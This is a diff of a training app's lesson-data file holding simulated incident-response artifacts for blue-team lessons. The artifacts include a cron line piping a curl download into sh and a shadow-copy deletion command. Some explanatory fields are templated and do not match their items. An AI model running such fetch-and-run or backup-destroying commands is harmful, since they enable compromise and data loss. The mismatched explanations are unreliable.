@@ -1127,12 +1286,20 @@ export const DEPTH_LIVE_EXAMPLES: LiveExampleMap = {
    "myth": "Containing one plane while tokens and rules persist",
    "reality": "Index does not prove data exfiltration; mailbox access audit required."
   },
-  "takeaway": "SC-200 competence is cross-plane evidence plus sequenced containment plus content."
+  "takeaway": "SC-200 competence is cross-plane evidence plus sequenced containment plus content.",
+  "tryView": {
+   "view": "incidents",
+   "label": "Work cloud incident in Incidents"
+  },
+  "attck": [
+   "T1078.004",
+   "T1098"
+  ]
  },
  "dnet-01": {
-  "title": "PCAP Depth: tshark Reconstruction and Flow Timelines \u2014 live artifact",
+  "title": "PCAP Depth: tshark Reconstruction and Flow Timelines — live artifact",
   "format": "pcap",
-  "source": "Packet capture analysis (SIMULATED training data) \u2014 SIMULATED synthetic training data",
+  "source": "Packet capture analysis (SIMULATED training data)",
   "tier": "Specialist",
   "artifact": "stream=4417 10.24.8.51:51344 -> 203.0.113.66:443 tls SNI=cdn-files.example dur=6h02m bytes=182KB\nintervals: 60s,61s,59s,60s,62s (jitter<4%) payload sizes 412-438B POST pattern\nstream=4418 10.24.8.51 -> 10.10.2.10:445 SYN x14, SYN-ACK x0, RST x14 (filtered)",
   "spots": [
@@ -1176,12 +1343,19 @@ export const DEPTH_LIVE_EXAMPLES: LiveExampleMap = {
    "myth": "Calling regularity proof without process correlation",
    "reality": "PCAP metadata does not reveal encrypted payload or owning process."
   },
-  "takeaway": "PCAP proves timing, size and success \u2014 correlate process for verdict."
+  "takeaway": "PCAP proves timing, size and success — correlate process for verdict.",
+  "tryView": {
+   "view": "network",
+   "label": "Reconstruct flows in Network"
+  },
+  "attck": [
+   "T1071.001"
+  ]
  },
  "dnet-02": {
-  "title": "PCAP Depth: DNS Tunnelling and TLS Exfiltration Patterns \u2014 live artifact",
+  "title": "PCAP Depth: DNS Tunnelling and TLS Exfiltration Patterns — live artifact",
   "format": "log",
-  "source": "DNS log plus flow export (SIMULATED training data) \u2014 SIMULATED synthetic training data",
+  "source": "DNS log plus flow export (SIMULATED training data)",
   "tier": "Specialist",
   "artifact": "host=WS-9021 parent=sync-data.example queries_1h=4210 unique_subdomains=4188 avg_label_len=58 entropy=4.6 record_types=TXT 92%\nflow: WS-9021 -> 203.0.113.90:443 bytes_out=48MB bytes_in=1.2MB dur=38m SNI=files-share.example first_seen=today",
   "spots": [
@@ -1225,14 +1399,22 @@ export const DEPTH_LIVE_EXAMPLES: LiveExampleMap = {
    "myth": "Alerting on long DNS labels without volume or parent context",
    "reality": "Patterns do not prove data content; host staging evidence required."
   },
-  "takeaway": "Allowed protocols carry theft; quantify pattern, join host, then contain."
+  "takeaway": "Allowed protocols carry theft; quantify pattern, join host, then contain.",
+  "tryView": {
+   "view": "network",
+   "label": "Spot DNS/TLS exfil in Network"
+  },
+  "attck": [
+   "T1071.004",
+   "T1041"
+  ]
  },
  "dcti-01": {
-  "title": "MISP Product Lab: Events, Attributes and Sharing \u2014 live artifact",
+  "title": "MISP Product Lab: Events, Attributes and Sharing — live artifact",
   "format": "table",
-  "source": "CTI case extract (SIMULATED training data) \u2014 SIMULATED synthetic training data",
+  "source": "CTI case extract (SIMULATED training data)",
   "tier": "Specialist",
-  "artifact": "campaign=FIN-8841 domains=cdn-files.example, payroll-verify.example ip=203.0.113.66\nsha256=9f2c\u2026a41b mutex=Global\\Mtx_8841 beacon_path=/api/v2/beacon\nvictim_context=finance sector, payroll lure, 2 hosts, no confirmed data loss\nsharing_intent=sector ISAC, TLP:AMBER, remove victim identifiers",
+  "artifact": "campaign=FIN-8841 domains=cdn-files.example, payroll-verify.example ip=203.0.113.66\nsha256=9f2c…a41b mutex=Global\\Mtx_8841 beacon_path=/api/v2/beacon\nvictim_context=finance sector, payroll lure, 2 hosts, no confirmed data loss\nsharing_intent=sector ISAC, TLP:AMBER, remove victim identifiers",
   "spots": [
    {
     "field": "campaign",
@@ -1274,12 +1456,19 @@ export const DEPTH_LIVE_EXAMPLES: LiveExampleMap = {
    "myth": "Publishing indicator dumps without context",
    "reality": "Indicators do not attribute the actor; galaxies need confidence labels."
   },
-  "takeaway": "Build events strangers can act on, share them without leaking victims."
+  "takeaway": "Build events strangers can act on, share them without leaking victims.",
+  "tryView": {
+   "view": "intel",
+   "label": "Pivot IOC attributes in Threat Intel"
+  },
+  "attck": [
+   "T1583"
+  ]
  },
  "dcti-02": {
-  "title": "OpenCTI Product Lab: Knowledge Graph and Intel Products \u2014 live artifact",
+  "title": "OpenCTI Product Lab: Knowledge Graph and Intel Products — live artifact",
   "format": "table",
-  "source": "OpenCTI export (SIMULATED training data) \u2014 SIMULATED synthetic training data",
+  "source": "OpenCTI export (SIMULATED training data)",
   "tier": "Specialist",
   "artifact": "intrusion-set=FIN-8841 --uses--> malware=LoaderX v2.4 --indicates--> domain cdn-files.example\ncampaign=Payroll Lure Jan --targets--> sector Finance --uses--> attack-pattern T1566.001\nobservable ip 203.0.113.66 confidence=75 marking=TLP:AMBER provenance=internal case XDR-8812",
   "spots": [
@@ -1323,576 +1512,674 @@ export const DEPTH_LIVE_EXAMPLES: LiveExampleMap = {
    "myth": "Treating graph proximity as attribution",
    "reality": "Graph links do not prove actor identity behind the intrusion set."
   },
-  "takeaway": "Model relationships with provenance, then answer campaign questions from the graph."
+  "takeaway": "Model relationships with provenance, then answer campaign questions from the graph.",
+  "tryView": {
+   "view": "intel",
+   "label": "Explore threat graph in Threat Intel"
+  },
+  "attck": [
+   "TA0042"
+  ]
  },
-"d301-07": {
- "title": "Hunt Engineering: Hypothesis, Telemetry Gaps and Negative Results — live artifact",
- "format": "log",
- "source": "Case extract (SIMULATED training data) — SIMULATED synthetic training data",
- "tier": "L3",
- "artifact": "hypothesis=certutil-download fleet=4200 window=30d hits=1 host=WS-FIN-014\ncoverage=process telemetry 30d, proxy 90d, dns 14d blind_spot=dns>14d",
- "spots": [
-  {
-   "field": "hypothesis",
-   "value": "WS-FIN-014",
-   "tone": "signal",
-   "why": "One-host scope inside stated coverage."
+ "d301-07": {
+  "title": "Hunt Engineering: Hypothesis, Telemetry Gaps and Negative Results — live artifact",
+  "format": "log",
+  "source": "Case extract (SIMULATED training data)",
+  "tier": "L3",
+  "artifact": "hypothesis=certutil-download fleet=4200 window=30d hits=1 host=WS-FIN-014\ncoverage=process telemetry 30d, proxy 90d, dns 14d blind_spot=dns>14d",
+  "spots": [
+   {
+    "field": "hypothesis",
+    "value": "WS-FIN-014",
+    "tone": "signal",
+    "why": "One-host scope inside stated coverage."
+   },
+   {
+    "field": "coverage",
+    "value": "dns>14d",
+    "tone": "pivot",
+    "why": "One-host scope inside stated coverage."
+   },
+   {
+    "field": "baseline",
+    "value": "hypothesis=certutil-download fleet=4200 ",
+    "tone": "normal",
+    "why": "Compare against the lesson baseline before concluding."
+   }
+  ],
+  "steps": [
+   "Hypothesis: Certutil downloads estate-wide in 30 days would show in process telemetry.",
+   "Hunt: Fleet query returns one host; negative across 4,200 endpoints recorded.",
+   "Convert: Sigma rule proposed with parent-process tuning and FP estimate."
+  ],
+  "baseline": "Hypothesis: normal is falsifiable, telemetry named; suspicious is vague 'find evil'.",
+  "pivotQuery": {
+   "dialect": "Audit",
+   "label": "Lesson pivot",
+   "query": "pivot evidence for d301-07 across identity, host and network planes"
   },
-  {
-   "field": "coverage",
-   "value": "dns>14d",
-   "tone": "pivot",
-   "why": "One-host scope inside stated coverage."
+  "trap": {
+   "myth": "Hunting without a hypothesis",
+   "reality": "Absence outside retention or in unlogged techniques."
   },
-  {
-   "field": "baseline",
-   "value": "hypothesis=certutil-download fleet=4200 ",
-   "tone": "normal",
-   "why": "Compare against the lesson baseline before concluding."
-  }
- ],
- "steps": [
-  "Hypothesis: Certutil downloads estate-wide in 30 days would show in process telemetry.",
-  "Hunt: Fleet query returns one host; negative across 4,200 endpoints recorded.",
-  "Convert: Sigma rule proposed with parent-process tuning and FP estimate."
- ],
- "baseline": "Hypothesis: normal is falsifiable, telemetry named; suspicious is vague 'find evil'.",
- "pivotQuery": {
-  "dialect": "Audit",
-  "label": "Lesson pivot",
-  "query": "pivot evidence for d301-07 across identity, host and network planes"
+  "takeaway": "Engineered hunts produce decisions even when they find nothing — that is the senior difference.",
+  "tryView": {
+   "view": "hunt",
+   "label": "Test hypotheses in Threat Hunt"
+  },
+  "attck": [
+   "TA0005"
+  ]
  },
- "trap": {
-  "myth": "Hunting without a hypothesis",
-  "reality": "Absence outside retention or in unlogged techniques."
+ "d301-08": {
+  "title": "Ransomware DFIR: Encryption Timeline, Shadow Copies and Recovery Decisions — live artifact",
+  "format": "log",
+  "source": "Case extract (SIMULATED training data)",
+  "tier": "L3",
+  "artifact": "vssadmin delete shadows 02:58 host=FS-01\nfile_mod_burst=18240 files 03:12 ransom_note=README-RESTORE.txt\nbackup=immutable copy 21:00 restore_test=passed 2026-12-20",
+  "spots": [
+   {
+    "field": "host",
+    "value": "FS-01",
+    "tone": "signal",
+    "why": "Encryption sequence and a tested recovery point."
+   },
+   {
+    "field": "file_mod_burst",
+    "value": "README-RESTORE.txt",
+    "tone": "pivot",
+    "why": "Encryption sequence and a tested recovery point."
+   },
+   {
+    "field": "backup",
+    "value": "passed 2026-12-20",
+    "tone": "pivot",
+    "why": "Encryption sequence and a tested recovery point."
+   },
+   {
+    "field": "baseline",
+    "value": "vssadmin delete shadows 02:58 host=FS-01",
+    "tone": "normal",
+    "why": "Compare against the lesson baseline before concluding."
+   }
+  ],
+  "steps": [
+   "Timeline: VSS deletion 02:58, encryption burst 03:12, detection 03:40.",
+   "Scope: Identity persistence found; privileged resets before restore.",
+   "Recover: Immutable backup restored, RPO 6h, RTO 11h reported."
+  ],
+  "baseline": "Backups: normal is immutable, restore-tested; suspicious is job success emails only.",
+  "pivotQuery": {
+   "dialect": "Audit",
+   "label": "Lesson pivot",
+   "query": "pivot evidence for d301-08 across identity, host and network planes"
+  },
+  "trap": {
+   "myth": "Restoring before eradicating persistence",
+   "reality": "That exfiltration did or did not happen."
+  },
+  "takeaway": "Ransomware response is timeline, eradication and proven recovery — in that order.",
+  "tryView": {
+   "view": "incidents",
+   "label": "Review IR timeline in Incidents"
+  },
+  "attck": [
+   "T1486",
+   "T1490"
+  ]
  },
- "takeaway": "Engineered hunts produce decisions even when they find nothing — that is the senior difference."
-},
-"d301-08": {
- "title": "Ransomware DFIR: Encryption Timeline, Shadow Copies and Recovery Decisions — live artifact",
- "format": "log",
- "source": "Case extract (SIMULATED training data) — SIMULATED synthetic training data",
- "tier": "L3",
- "artifact": "vssadmin delete shadows 02:58 host=FS-01\nfile_mod_burst=18240 files 03:12 ransom_note=README-RESTORE.txt\nbackup=immutable copy 21:00 restore_test=passed 2026-12-20",
- "spots": [
-  {
-   "field": "host",
-   "value": "FS-01",
-   "tone": "signal",
-   "why": "Encryption sequence and a tested recovery point."
+ "d301-09": {
+  "title": "Linux DFIR: Journal, Auditd, Cron and SSH Persistence — live artifact",
+  "format": "log",
+  "source": "Case extract (SIMULATED training data)",
+  "tier": "L3",
+  "artifact": "auth.log Accepted publickey for deploy from 203.0.113.55 fingerprint=SHA256:abc\ncron /etc/cron.d/updater curl https://cdn-files.example/x | sh\nauthorized_keys new key comment=backup@laptop systemd timer=update-check.timer",
+  "spots": [
+   {
+    "field": "fingerprint",
+    "value": "SHA256:abc",
+    "tone": "signal",
+    "why": "New SSH access plus three persistence mechanisms."
+   },
+   {
+    "field": "sh",
+    "value": "cron /etc/cron.d/updater curl https://cd",
+    "tone": "pivot",
+    "why": "New SSH access plus three persistence mechanisms."
+   },
+   {
+    "field": "comment",
+    "value": "update-check.timer",
+    "tone": "pivot",
+    "why": "New SSH access plus three persistence mechanisms."
+   },
+   {
+    "field": "baseline",
+    "value": "auth.log Accepted publickey for deploy f",
+    "tone": "normal",
+    "why": "Compare against the lesson baseline before concluding."
+   }
+  ],
+  "steps": [
+   "Trail: auth.log: publickey accept from new IP, sudo to root.",
+   "Persistence: Cron + authorized_keys + systemd timer found.",
+   "Eradicate: All three removed, keys rotated, fleet hunt negative."
+  ],
+  "baseline": "Attribution: normal is auditd auid chain; suspicious is shell history.",
+  "pivotQuery": {
+   "dialect": "Audit",
+   "label": "Lesson pivot",
+   "query": "pivot evidence for d301-09 across identity, host and network planes"
   },
-  {
-   "field": "file_mod_burst",
-   "value": "README-RESTORE.txt",
-   "tone": "pivot",
-   "why": "Encryption sequence and a tested recovery point."
+  "trap": {
+   "myth": "Trusting shell history",
+   "reality": "Which human held the key."
   },
-  {
-   "field": "backup",
-   "value": "passed 2026-12-20",
-   "tone": "pivot",
-   "why": "Encryption sequence and a tested recovery point."
+  "takeaway": "Linux DFIR is auid attribution plus a complete persistence catalogue — partial eradication is re-compromise.",
+  "tryView": {
+   "view": "terminal",
+   "label": "Inspect Linux logs in SIEM Terminal"
   },
-  {
-   "field": "baseline",
-   "value": "vssadmin delete shadows 02:58 host=FS-01",
-   "tone": "normal",
-   "why": "Compare against the lesson baseline before concluding."
-  }
- ],
- "steps": [
-  "Timeline: VSS deletion 02:58, encryption burst 03:12, detection 03:40.",
-  "Scope: Identity persistence found; privileged resets before restore.",
-  "Recover: Immutable backup restored, RPO 6h, RTO 11h reported."
- ],
- "baseline": "Backups: normal is immutable, restore-tested; suspicious is job success emails only.",
- "pivotQuery": {
-  "dialect": "Audit",
-  "label": "Lesson pivot",
-  "query": "pivot evidence for d301-08 across identity, host and network planes"
+  "attck": [
+   "T1053.003",
+   "T1098.004"
+  ]
  },
- "trap": {
-  "myth": "Restoring before eradicating persistence",
-  "reality": "That exfiltration did or did not happen."
+ "dcloud-07": {
+  "title": "Entra ID Protection: Risk, Conditional Access Evaluation and Token Replay — live artifact",
+  "format": "log",
+  "source": "Case extract (SIMULATED training data)",
+  "tier": "Specialist",
+  "artifact": "user=m.petrova risk=high anonymizedIPAddress result=success app=Exchange\nCA policies applied: MFA satisfied (replayed session) device=unknown\ntokenIssuerAnomaly=medium ASN change mid-session",
+  "spots": [
+   {
+    "field": "user",
+    "value": "Exchange",
+    "tone": "signal",
+    "why": "Successful high-risk access consistent with token replay."
+   },
+   {
+    "field": "device",
+    "value": "unknown",
+    "tone": "pivot",
+    "why": "Successful high-risk access consistent with token replay."
+   },
+   {
+    "field": "tokenIssuerAnomaly",
+    "value": "medium ASN change mid-session",
+    "tone": "pivot",
+    "why": "Successful high-risk access consistent with token replay."
+   },
+   {
+    "field": "baseline",
+    "value": "user=m.petrova risk=high anonymizedIPAdd",
+    "tone": "normal",
+    "why": "Compare against the lesson baseline before concluding."
+   }
+  ],
+  "steps": [
+   "Risk: Anonymized IP + unfamiliar features, CA required MFA, token replay suspected.",
+   "Contain: Sessions revoked, password reset, inbox rules checked.",
+   "Harden: Legacy auth blocked, break-glass alerting verified."
+  ],
+  "baseline": "Risk: normal is probability input to policy; suspicious is verdict.",
+  "pivotQuery": {
+   "dialect": "Audit",
+   "label": "Lesson pivot",
+   "query": "pivot evidence for dcloud-07 across identity, host and network planes"
+  },
+  "trap": {
+   "myth": "Password reset without session revocation",
+   "reality": "That MFA was freshly performed by the user."
+  },
+  "takeaway": "Identity response is sessions and policy evaluation — passwords are only one factor.",
+  "tryView": {
+   "view": "triage",
+   "label": "Open Entra Vault in Alert Triage"
+  },
+  "attck": [
+   "T1528",
+   "T1550.004"
+  ]
  },
- "takeaway": "Ransomware response is timeline, eradication and proven recovery — in that order."
-},
-"d301-09": {
- "title": "Linux DFIR: Journal, Auditd, Cron and SSH Persistence — live artifact",
- "format": "log",
- "source": "Case extract (SIMULATED training data) — SIMULATED synthetic training data",
- "tier": "L3",
- "artifact": "auth.log Accepted publickey for deploy from 203.0.113.55 fingerprint=SHA256:abc\ncron /etc/cron.d/updater curl https://cdn-files.example/x | sh\nauthorized_keys new key comment=backup@laptop systemd timer=update-check.timer",
- "spots": [
-  {
-   "field": "fingerprint",
-   "value": "SHA256:abc",
-   "tone": "signal",
-   "why": "New SSH access plus three persistence mechanisms."
+ "dcloud-08": {
+  "title": "AWS Control Plane: CloudTrail, IAM Persistence and GuardDuty Triage — live artifact",
+  "format": "log",
+  "source": "Case extract (SIMULATED training data)",
+  "tier": "Specialist",
+  "artifact": "CreateAccessKey user=deploy source=203.0.113.55\nPutBucketPolicy bucket=finance-exports principal=* \nModifySnapshotAttribute snapshot=snap-01 shared=external-account",
+  "spots": [
+   {
+    "field": "user",
+    "value": "203.0.113.55",
+    "tone": "signal",
+    "why": "Credential creation plus public storage and snapshot sharing."
+   },
+   {
+    "field": "bucket",
+    "value": "*",
+    "tone": "pivot",
+    "why": "Credential creation plus public storage and snapshot sharing."
+   },
+   {
+    "field": "snapshot",
+    "value": "external-account",
+    "tone": "pivot",
+    "why": "Credential creation plus public storage and snapshot sharing."
+   },
+   {
+    "field": "baseline",
+    "value": "CreateAccessKey user=deploy source=203.0",
+    "tone": "normal",
+    "why": "Compare against the lesson baseline before concluding."
+   }
+  ],
+  "steps": [
+   "Trail: CreateAccessKey + PutBucketPolicy from new ASN.",
+   "Persistence: Second key and widened role trust found.",
+   "Contain: Keys disabled, sessions revoked, sharing reverted."
+  ],
+  "baseline": "Logging: normal is organization trail, all regions; suspicious is single account trail.",
+  "pivotQuery": {
+   "dialect": "Audit",
+   "label": "Lesson pivot",
+   "query": "pivot evidence for dcloud-08 across identity, host and network planes"
   },
-  {
-   "field": "sh",
-   "value": "cron /etc/cron.d/updater curl https://cd",
-   "tone": "pivot",
-   "why": "New SSH access plus three persistence mechanisms."
+  "trap": {
+   "myth": "Rotating one key of two",
+   "reality": "Data actually read from the bucket."
   },
-  {
-   "field": "comment",
-   "value": "update-check.timer",
-   "tone": "pivot",
-   "why": "New SSH access plus three persistence mechanisms."
+  "takeaway": "AWS IR is CloudTrail truth plus a complete IAM persistence sweep.",
+  "tryView": {
+   "view": "triage",
+   "label": "Review CloudTrail alerts in Alert Triage"
   },
-  {
-   "field": "baseline",
-   "value": "auth.log Accepted publickey for deploy f",
-   "tone": "normal",
-   "why": "Compare against the lesson baseline before concluding."
-  }
- ],
- "steps": [
-  "Trail: auth.log: publickey accept from new IP, sudo to root.",
-  "Persistence: Cron + authorized_keys + systemd timer found.",
-  "Eradicate: All three removed, keys rotated, fleet hunt negative."
- ],
- "baseline": "Attribution: normal is auditd auid chain; suspicious is shell history.",
- "pivotQuery": {
-  "dialect": "Audit",
-  "label": "Lesson pivot",
-  "query": "pivot evidence for d301-09 across identity, host and network planes"
+  "attck": [
+   "T1098.001",
+   "T1078.004"
+  ]
  },
- "trap": {
-  "myth": "Trusting shell history",
-  "reality": "Which human held the key."
+ "dcloud-09": {
+  "title": "Kubernetes and Container IR: Audit Logs, Image Provenance and Runtime Escape — live artifact",
+  "format": "log",
+  "source": "Case extract (SIMULATED training data)",
+  "tier": "Specialist",
+  "artifact": "verb=create resource=pods/exec user=system:serviceaccount:prod:api src=203.0.113.55\nverb=get resource=secrets name=db-creds\npod spec privileged=true hostPath=/ capabilities=SYS_ADMIN",
+  "spots": [
+   {
+    "field": "verb",
+    "value": "203.0.113.55",
+    "tone": "signal",
+    "why": "Exec, secret access and an escape-ready pod spec."
+   },
+   {
+    "field": "verb",
+    "value": "db-creds",
+    "tone": "pivot",
+    "why": "Exec, secret access and an escape-ready pod spec."
+   },
+   {
+    "field": "privileged",
+    "value": "SYS_ADMIN",
+    "tone": "pivot",
+    "why": "Exec, secret access and an escape-ready pod spec."
+   },
+   {
+    "field": "baseline",
+    "value": "verb=create resource=pods/exec user=syst",
+    "tone": "normal",
+    "why": "Compare against the lesson baseline before concluding."
+   }
+  ],
+  "steps": [
+   "Audit: exec + secret read by service account from new IP.",
+   "Escape: hostPath + SYS_ADMIN, metadata accessed.",
+   "Contain: Node cordoned, volumes snapshotted, identity revoked."
+  ],
+  "baseline": "Provenance: normal is digest-pinned, signed images; suspicious is mutable tags.",
+  "pivotQuery": {
+   "dialect": "Audit",
+   "label": "Lesson pivot",
+   "query": "pivot evidence for dcloud-09 across identity, host and network planes"
+  },
+  "trap": {
+   "myth": "Deleting pods before capturing logs",
+   "reality": "Which data left the cluster."
+  },
+  "takeaway": "Container IR is audit verbs, provenance and escape paths — preserve before evicting.",
+  "tryView": {
+   "view": "incidents",
+   "label": "Contain container IR in Incidents"
+  },
+  "attck": [
+   "T1611",
+   "T1609"
+  ]
  },
- "takeaway": "Linux DFIR is auid attribution plus a complete persistence catalogue — partial eradication is re-compromise."
-},
-"dcloud-07": {
- "title": "Entra ID Protection: Risk, Conditional Access Evaluation and Token Replay — live artifact",
- "format": "log",
- "source": "Case extract (SIMULATED training data) — SIMULATED synthetic training data",
- "tier": "Specialist",
- "artifact": "user=m.petrova risk=high anonymizedIPAddress result=success app=Exchange\nCA policies applied: MFA satisfied (replayed session) device=unknown\ntokenIssuerAnomaly=medium ASN change mid-session",
- "spots": [
-  {
-   "field": "user",
-   "value": "Exchange",
-   "tone": "signal",
-   "why": "Successful high-risk access consistent with token replay."
+ "ddet-01": {
+  "title": "Detection-as-Code: Sigma Lifecycle, Tests and CI Gates — live artifact",
+  "format": "log",
+  "source": "Case extract (SIMULATED training data)",
+  "tier": "Specialist",
+  "artifact": "rule=certutil-download owner=det-team attck=T1105\nfixtures positive=3 negative=5 backends=spl,kql ci=pass\naudit_mode=7d volume=14/day fp=2%",
+  "spots": [
+   {
+    "field": "rule",
+    "value": "T1105",
+    "tone": "signal",
+    "why": "Tested rule with measured rollout data."
+   },
+   {
+    "field": "positive",
+    "value": "pass",
+    "tone": "pivot",
+    "why": "Tested rule with measured rollout data."
+   },
+   {
+    "field": "audit_mode",
+    "value": "2%",
+    "tone": "pivot",
+    "why": "Tested rule with measured rollout data."
+   },
+   {
+    "field": "baseline",
+    "value": "rule=certutil-download owner=det-team at",
+    "tone": "normal",
+    "why": "Compare against the lesson baseline before concluding."
+   }
+  ],
+  "steps": [
+   "Fixtures: Attack event fires; admin certutil -verify does not.",
+   "CI: Conversion to SPL/KQL tested, cost checked.",
+   "Rollout: Audit mode 7 days, FP rate 2%, promoted."
+  ],
+  "baseline": "Testing: normal is positive + negative fixtures; suspicious is only attack sample.",
+  "pivotQuery": {
+   "dialect": "Audit",
+   "label": "Lesson pivot",
+   "query": "pivot evidence for ddet-01 across identity, host and network planes"
   },
-  {
-   "field": "device",
-   "value": "unknown",
-   "tone": "pivot",
-   "why": "Successful high-risk access consistent with token replay."
+  "trap": {
+   "myth": "Alerting day one without volume data",
+   "reality": "Future telemetry changes."
   },
-  {
-   "field": "tokenIssuerAnomaly",
-   "value": "medium ASN change mid-session",
-   "tone": "pivot",
-   "why": "Successful high-risk access consistent with token replay."
+  "takeaway": "Detection-as-code is software engineering applied to adversary behaviour.",
+  "tryView": {
+   "view": "detections",
+   "label": "Test Sigma rules in Detections"
   },
-  {
-   "field": "baseline",
-   "value": "user=m.petrova risk=high anonymizedIPAdd",
-   "tone": "normal",
-   "why": "Compare against the lesson baseline before concluding."
-  }
- ],
- "steps": [
-  "Risk: Anonymized IP + unfamiliar features, CA required MFA, token replay suspected.",
-  "Contain: Sessions revoked, password reset, inbox rules checked.",
-  "Harden: Legacy auth blocked, break-glass alerting verified."
- ],
- "baseline": "Risk: normal is probability input to policy; suspicious is verdict.",
- "pivotQuery": {
-  "dialect": "Audit",
-  "label": "Lesson pivot",
-  "query": "pivot evidence for dcloud-07 across identity, host and network planes"
+  "attck": [
+   "T1105"
+  ]
  },
- "trap": {
-  "myth": "Password reset without session revocation",
-  "reality": "That MFA was freshly performed by the user."
+ "ddet-02": {
+  "title": "Telemetry Engineering: Coverage, Cost and Data Quality — live artifact",
+  "format": "log",
+  "source": "Case extract (SIMULATED training data)",
+  "tier": "Specialist",
+  "artifact": "source=process_creation volume=1.2M/day commandline_field=missing\nsource=dns volume drop 98% at 02:00 retention=30d dwell_estimate=60d",
+  "spots": [
+   {
+    "field": "source",
+    "value": "missing",
+    "tone": "signal",
+    "why": "Field gap, source outage and retention shortfall."
+   },
+   {
+    "field": "source",
+    "value": "60d",
+    "tone": "pivot",
+    "why": "Field gap, source outage and retention shortfall."
+   },
+   {
+    "field": "baseline",
+    "value": "source=process_creation volume=1.2M/day ",
+    "tone": "normal",
+    "why": "Compare against the lesson baseline before concluding."
+   }
+  ],
+  "steps": [
+   "Gap: Encoded-PowerShell detection blind; field mapping fixed.",
+   "Quality: Ingestion anomaly alert added per source.",
+   "Cost: Debug noise filtered, summary index for baselines."
+  ],
+  "baseline": "Coverage: normal is technique + field + retention; suspicious is tool installed.",
+  "pivotQuery": {
+   "dialect": "Audit",
+   "label": "Lesson pivot",
+   "query": "pivot evidence for ddet-02 across identity, host and network planes"
+  },
+  "trap": {
+   "myth": "Coverage claims without fields",
+   "reality": "Attacker presence."
+  },
+  "takeaway": "Telemetry is the detection product — rules are only its interface.",
+  "tryView": {
+   "view": "detections",
+   "label": "Audit coverage in Detections"
+  },
+  "attck": [
+   "TA0112"
+  ]
  },
- "takeaway": "Identity response is sessions and policy evaluation — passwords are only one factor."
-},
-"dcloud-08": {
- "title": "AWS Control Plane: CloudTrail, IAM Persistence and GuardDuty Triage — live artifact",
- "format": "log",
- "source": "Case extract (SIMULATED training data) — SIMULATED synthetic training data",
- "tier": "Specialist",
- "artifact": "CreateAccessKey user=deploy source=203.0.113.55\nPutBucketPolicy bucket=finance-exports principal=* \nModifySnapshotAttribute snapshot=snap-01 shared=external-account",
- "spots": [
-  {
-   "field": "user",
-   "value": "203.0.113.55",
-   "tone": "signal",
-   "why": "Credential creation plus public storage and snapshot sharing."
+ "ddet-03": {
+  "title": "Efficacy: Purple-Team Validation, False-Positive Economics and Tuning — live artifact",
+  "format": "log",
+  "source": "Case extract (SIMULATED training data)",
+  "tier": "Specialist",
+  "artifact": "atomic=T1059.001 encoded powershell detected=4min queue=yes\nrule volume=11/week tp=8 fp=3 handling=12min exclusion=build-server expiry=90d",
+  "spots": [
+   {
+    "field": "atomic",
+    "value": "yes",
+    "tone": "signal",
+    "why": "End-to-end detection with priced false positives."
+   },
+   {
+    "field": "volume",
+    "value": "90d",
+    "tone": "pivot",
+    "why": "End-to-end detection with priced false positives."
+   },
+   {
+    "field": "baseline",
+    "value": "atomic=T1059.001 encoded powershell dete",
+    "tone": "normal",
+    "why": "Compare against the lesson baseline before concluding."
+   }
+  ],
+  "steps": [
+   "Atomic: Technique executed, alert reached queue in 4 min.",
+   "Economics: FP 3/week x 12 min — acceptable for severity.",
+   "Tuning: Build-server exclusion signed, 90-day expiry."
+  ],
+  "baseline": "Validation: normal is telemetry to queue end to end; suspicious is rule fires in siem.",
+  "pivotQuery": {
+   "dialect": "Audit",
+   "label": "Lesson pivot",
+   "query": "pivot evidence for ddet-03 across identity, host and network planes"
   },
-  {
-   "field": "bucket",
-   "value": "*",
-   "tone": "pivot",
-   "why": "Credential creation plus public storage and snapshot sharing."
+  "trap": {
+   "myth": "SIEM-only validation",
+   "reality": "Coverage of other techniques."
   },
-  {
-   "field": "snapshot",
-   "value": "external-account",
-   "tone": "pivot",
-   "why": "Credential creation plus public storage and snapshot sharing."
+  "takeaway": "Efficacy is measured in the queue, priced in analyst minutes.",
+  "tryView": {
+   "view": "detections",
+   "label": "Review tuning metrics in Detections"
   },
-  {
-   "field": "baseline",
-   "value": "CreateAccessKey user=deploy source=203.0",
-   "tone": "normal",
-   "why": "Compare against the lesson baseline before concluding."
-  }
- ],
- "steps": [
-  "Trail: CreateAccessKey + PutBucketPolicy from new ASN.",
-  "Persistence: Second key and widened role trust found.",
-  "Contain: Keys disabled, sessions revoked, sharing reverted."
- ],
- "baseline": "Logging: normal is organization trail, all regions; suspicious is single account trail.",
- "pivotQuery": {
-  "dialect": "Audit",
-  "label": "Lesson pivot",
-  "query": "pivot evidence for dcloud-08 across identity, host and network planes"
+  "attck": [
+   "TA0005"
+  ]
  },
- "trap": {
-  "myth": "Rotating one key of two",
-  "reality": "Data actually read from the bucket."
+ "dcti-03": {
+  "title": "Structured Analysis: ACH, Key Assumptions and Bias Control — live artifact",
+  "format": "log",
+  "source": "Case extract (SIMULATED training data)",
+  "tier": "Specialist",
+  "artifact": "hypotheses=affiliate,state,false-flag evidence rows=14\nleast inconsistent=affiliate key assumption=telemetry completeness (medium)\ndecision=hunt+warn deadline=24h",
+  "spots": [
+   {
+    "field": "hypotheses",
+    "value": "14",
+    "tone": "signal",
+    "why": "Competing hypotheses scored with assumptions stated."
+   },
+   {
+    "field": "inconsistent",
+    "value": "telemetry completeness (medium)",
+    "tone": "pivot",
+    "why": "Competing hypotheses scored with assumptions stated."
+   },
+   {
+    "field": "decision",
+    "value": "24h",
+    "tone": "pivot",
+    "why": "Competing hypotheses scored with assumptions stated."
+   },
+   {
+    "field": "baseline",
+    "value": "hypotheses=affiliate,state,false-flag ev",
+    "tone": "normal",
+    "why": "Compare against the lesson baseline before concluding."
+   }
+  ],
+  "steps": [
+   "ACH: Three hypotheses scored against evidence; affiliate least inconsistent.",
+   "Assumptions: Telemetry completeness rated medium; gaps stated.",
+   "Product: Decision brief: hunt + warn, confidence calibrated."
+  ],
+  "baseline": "Hypotheses: normal is competing, disconfirmation sought; suspicious is one favourite.",
+  "pivotQuery": {
+   "dialect": "Audit",
+   "label": "Lesson pivot",
+   "query": "pivot evidence for dcti-03 across identity, host and network planes"
+  },
+  "trap": {
+   "myth": "Confirming only the favourite hypothesis",
+   "reality": "True attribution."
+  },
+  "takeaway": "Structured analysis makes being wrong harder and changing your mind cheaper.",
+  "tryView": {
+   "view": "intel",
+   "label": "Compare hypotheses in Threat Intel"
+  },
+  "attck": [
+   "TA0043"
+  ]
  },
- "takeaway": "AWS IR is CloudTrail truth plus a complete IAM persistence sweep."
-},
-"dcloud-09": {
